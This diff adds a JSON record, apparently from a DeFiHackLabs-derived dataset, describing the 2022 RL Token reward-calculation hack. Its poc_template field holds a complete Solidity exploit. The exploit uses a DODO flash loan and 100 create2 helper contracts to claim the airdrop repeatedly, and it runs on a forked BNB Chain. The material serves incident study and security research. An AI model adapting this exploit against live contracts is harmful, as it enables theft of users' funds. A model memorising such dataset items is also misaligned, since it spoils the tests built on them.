@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20221001_rl_token",
+  "slug": "rltoken_incorrectreward",
+  "vuln_type": "Incorrect Reward calculation",
+  "protocol_name": "RL Token",
+  "attack_date": "2022-10-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RL Token - Incorrect Reward calculation",
+  "poc_template": "//SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// Report https://twitter.com/CertiKAlert/status/1576195971003858944\n// Attacker : 0x08e08f4b701d33c253ad846868424c1f3c9a4db3\n// Attack Contract : 0x5EfD021Ab403B5b6bBD30fd2E3C26f83f03163d4\n// Vulnerable Contract : https://bscscan.com/address/0x4bbfae575dd47bcfd5770ab4bc54eb83db088888\n// Attack Tx  0xe15d261403612571edf8ea8be78458b88989cf1877f0b51af9159a76b74cb466\ninterface IDODO {\n    function flashLoan(uint256 baseAmount, uint256 quoteAmount, address assetTo, bytes calldata data) external;\n\n    function _BASE_TOKEN_() external view returns (address);\n}\n\ninterface RLLpIncentive {\n    function distributeAirdrop(\n        address user\n    ) external;\n}\n\ncontract AirDropRewardContract {\n    IERC20 RL = IERC20(0x4bBfae575Dd47BCFD5770AB4bC54Eb83DB088888);\n    RLLpIncentive RLL = RLLpIncentive(0x335ddcE3f07b0bdaFc03F56c1b30D3b269366666);\n    IERC20 Pair = IERC20(0xD9578d4009D9CC284B32D19fE58FfE5113c04A5e);\n\n    constructor() {\n        RL.transfer(address(this), 0);\n    }\n\n    function airDropReward(\n        address receiver\n    ) external {\n        RLL.distributeAirdrop(address(this));\n        RL.transfer(receiver, RL.balanceOf(address(this)));\n        Pair.transfer(receiver, Pair.balanceOf(address(this)));\n    }\n}\n\ncontract ContractTest is Test {\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 RL = IERC20(0x4bBfae575Dd47BCFD5770AB4bC54Eb83DB088888);\n    RLLpIncentive RLL = RLLpIncentive(0x335ddcE3f07b0bdaFc03F56c1b30D3b269366666);\n    IDODO dodo = IDODO(0xD7B7218D778338Ea05f5Ecce82f86D365E25dBCE);\n    IERC20 Pair = IERC20(0xD9578d4009D9CC284B32D19fE58FfE5113c04A5e);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    address[] public contractAddress;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 21_794_289);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Start] Attacker USDT balance before exploit\", USDT.balanceOf(address(this)), 18);\n\n        USDT.approve(address(Router), ~uint256(0));\n        RL.approve(address(Router), ~uint256(0));\n        Pair.approve(address(Router), ~uint256(0));\n        airDropContractFactory();\n        //change timestamp to pass check\n        cheats.warp(block.timestamp + 24 * 60 * 60);\n        dodo.flashLoan(0, 450_000 * 1e18, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        buyRLAndAddLiquidity();\n        //claimAirDrop\n        for (uint256 i = 0; i < contractAddress.length; i++) {\n            Pair.transfer(contractAddress[i], Pair.balanceOf(address(this)));\n            (bool success,) = contractAddress[i].call(abi.encodeWithSignature(\"airDropReward(address)\", address(this)));\n            require(success);\n        }\n\n        removeLiquidityAndSellRL();\n        USDT.transfer(msg.sender, 450_000 * 1e18);\n    }\n\n    function buyRLAndAddLiquidity() public {\n        address[] memory path = new address[](2);\n        path[0] = address(USDT);\n        path[1] = address(RL);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            150_000 * 1e18, 0, path, address(this), block.timestamp\n        );\n\n        Router.addLiquidity(\n            address(USDT),\n            address(RL),\n            USDT.balanceOf(address(this)),\n            RL.balanceOf(address(this)),\n            0,\n            0,\n            address(this),\n            block.timestamp\n        );\n    }\n\n    function removeLiquidityAndSellRL() public {\n        Router.removeLiquidity(\n            address(USDT), address(RL), Pair.balanceOf(address(this)), 0, 0, address(this), block.timestamp\n        );\n\n        address[] memory path = new address[](2);\n        path[0] = address(RL);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            RL.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function airDropContractFactory() public {\n        address _add;\n        bytes memory bytecode = type(AirDropRewardContract).creationCode;\n        for (uint256 _salt = 0; _salt < 100; _salt++) {\n            assembly {\n                _add := create2(0, add(bytecode, 32), mload(bytecode), _salt)\n            }\n            contractAddress.push(_add);\n        }\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-10/RL_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
